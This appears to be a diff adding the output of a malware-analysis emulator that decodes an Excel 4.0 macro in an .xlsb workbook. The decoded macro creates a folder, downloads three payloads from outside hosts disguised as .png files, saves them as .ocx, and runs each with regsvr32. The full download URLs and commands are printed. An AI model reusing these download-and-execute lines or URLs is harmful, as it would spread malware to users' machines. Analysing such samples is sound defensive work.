@@ -1,0 +1,31 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: GERGEGSFWG!F1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: GERGEGSFWG!F1
+XLM:F9                                           , FullEvaluation    , FORMULA(=,Vuk2!C14)
+XLM:F9                                           , FullEvaluation    , FORMULA(A,Vuk3!D13)
+XLM:F9                                           , FullEvaluation    , FORMULA(L,Vuk4!G7)
+XLM:F9                                           , FullEvaluation    , FORMULA(e,Vuk5!E2)
+XLM:F9                                           , FullEvaluation    , FORMULA(C,Vuk6!B13)
+XLM:F9                                           , FullEvaluation    , FORMULA(r,Vuk7!F8)
+XLM:F9                                           , FullEvaluation    , FORMULA(o,Vuk1!F2)
+XLM:F9                                           , FullEvaluation    , FORMULA("CALL(""Kernel32"",""CreateDirectoryA"",""JCJ"",""C:\Rimta"",0)",F15)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Rimta",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:F9                                           , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""ttps://lms.chavest.com/3uZwYJrR1N0/yn.p""&""n""&""g"",""C:\Rimta\uxx1.ocx"",0,0)",F17)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://lms.chavest.com/3uZwYJrR1N0/yn.png","C:\Rimta\uxx1.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:F9                                           , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""ttp""&""s://irrigakit.com.br/pTWsb8DRh/yn.p""&""n""&""g"",""C:\Rimta\uxx2.ocx"",0,0)",F19)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://irrigakit.com.br/pTWsb8DRh/yn.png","C:\Rimta\uxx2.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:F9                                           , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""ttp""&""s://elmamamobil.com/Ub71p2iINJ35/yn.p""&""n""&""g"",""C:\Rimta\uxx3.ocx"",0,0)",F21)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://elmamamobil.com/Ub71p2iINJ35/yn.png","C:\Rimta\uxx3.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:F9                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Rimta\uxx1.ocx"")",F23)
+XLM:F9                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Rimta\uxx2.ocx"")",F25)
+XLM:F9                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Rimta\uxx3.ocx"")",F27)
+XLM:F9                                           , FullEvaluation    , FORMULA("RETURN()",F30)
+XLM:F9                                           , FullEvaluation    , false
+XLM:F15                                          , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Rimta",0)
+XLM:F17                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://lms.chavest.com/3uZwYJrR1N0/yn.png","C:\Rimta\uxx1.ocx",0,0)
+XLM:F19                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://irrigakit.com.br/pTWsb8DRh/yn.png","C:\Rimta\uxx2.ocx",0,0)
+XLM:F21                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://elmamamobil.com/Ub71p2iINJ35/yn.png","C:\Rimta\uxx3.ocx",0,0)
+XLM:F23                                          , HostAction        , EXEC("regsvr32 C:\Rimta\uxx1.ocx")
+XLM:F25                                          , HostAction        , EXEC("regsvr32 C:\Rimta\uxx2.ocx")
+XLM:F27                                          , HostAction        , EXEC("regsvr32 C:\Rimta\uxx3.ocx")
+XLM:F30                                          , FullEvaluation    , RETURN()
